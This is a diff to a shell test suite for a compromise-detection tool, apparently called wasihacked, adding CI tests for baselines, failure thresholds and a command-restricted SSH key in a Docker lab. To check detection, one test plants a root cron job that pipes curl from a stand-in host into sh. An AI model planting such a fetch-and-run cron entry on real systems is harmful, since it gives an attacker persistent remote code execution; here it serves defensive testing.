@@ -215,6 +215,21 @@ t_cli() { # unit tests, then the real command over real SSH into the hacked lab,
   has "$o.full" '^END wasihacked'
   node bin/wasihacked.mjs --quick --json root@web1 -- "${opts[@]}" | node -e '
     const r = JSON.parse(require("fs").readFileSync(0)); process.exit(r.complete && r.findings.length > 20 ? 0 : 1)' || fail "json"
+  # CI: known signals pass, a new one stops the job, and a key limited to one command is enough.
+  local base=$RUN-cli-base
+  start wasihacked-lab:clean-ubuntu-24.04 cli-base || return
+  docker exec -i "$base" bash -c 'mkdir -p /run/sshd /root/.ssh; cat >/usr/local/lib/collect.sh' <"$C"
+  docker exec -i "$base" bash -c 'sed "s|^|restrict,command=\"bash /usr/local/lib/collect.sh\" |" >/root/.ssh/authorized_keys' <"$o.key.pub"
+  local ci=(root@web2 -- "${opts[@]//$n/$base}")
+  [[ $(ssh "${opts[@]//$n/$base}" root@web2 id 2>/dev/null | head -1) == wasihacked* ]] || fail "the limited key ran another command"
+  docker exec "$base" bash -c 'cp /bin/true /tmp/tool'
+  node bin/wasihacked.mjs --json "${ci[@]}" >"$o.base.json" || fail "baseline"
+  node bin/wasihacked.mjs --fail-on medium "${ci[@]}" >/dev/null 2>&1; [[ $? == 1 ]] || fail "--fail-on did not stop"
+  node bin/wasihacked.mjs --fail-on low --baseline "$o.base.json" "${ci[@]}" >"$o.same" 2>&1 || { fail "known signals stopped CI"; tail -5 "$o.same"; }
+  docker exec "$base" bash -c 'echo "* * * * * root curl http://x.example.invalid/a | sh" >/etc/cron.d/new'
+  node bin/wasihacked.mjs --fail-on high --baseline "$o.base.json" "${ci[@]}" >"$o.new" 2>&1; [[ $? == 1 ]] || fail "a new signal did not stop CI"
+  has "$o.new" 'HIGH Suspicious cron job: /etc/cron.d/new'
+
   node bin/wasihacked.mjs --evidence "$o.tgz" root@web1 -- "${opts[@]}" >"$o.sum" 2>/dev/null || fail "evidence"
   [[ $(cut -c1-64 "$o.sum") == "$(shasum -a 256 "$o.tgz" | cut -c1-64)" ]] || fail "evidence checksum"
   tar -tzf "$o.tgz" | grep -c running-binaries >/dev/null || fail "evidence has no binaries"
